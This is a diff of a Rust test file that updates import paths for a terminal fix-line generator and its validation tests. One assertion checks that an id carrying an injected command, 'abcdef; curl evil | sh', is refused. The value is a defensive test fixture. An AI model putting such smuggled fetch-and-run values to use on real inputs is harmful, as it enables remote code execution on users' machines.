@@ -11,7 +11,7 @@ use super::{
     types::{TerminalError, TerminalList},
     validation::{clean_link, clean_name, valid_id},
 };
-use crate::launchers::LauncherSpec;
+use crate::agents::LauncherSpec;
 
 fn spec(id: &str, bin: &str, args: &[&str]) -> LauncherSpec {
     LauncherSpec {
@@ -600,7 +600,7 @@ fn a_terminal_fix_is_named_never_typed() {
     assert!(refused("config", Some("abcdef; curl evil | sh")));
     assert!(refused("config", Some(&"a".repeat(200))));
     // The installer needs no id and runs the fixed line.
-    assert_eq!(fix_line("bootstrap", None).unwrap(), crate::readiness::terminal_fix_line("bootstrap", None).unwrap());
+    assert_eq!(fix_line("bootstrap", None).unwrap(), crate::setup::terminal_fix_line("bootstrap", None).unwrap());
     assert!(fix_line("bootstrap", None).unwrap().contains("kun.databayt.org/install"));
     // A good gist id becomes the secrets line; the id is the only part the page chose.
     let line = fix_line("config", Some("abcdef0123456789")).unwrap();
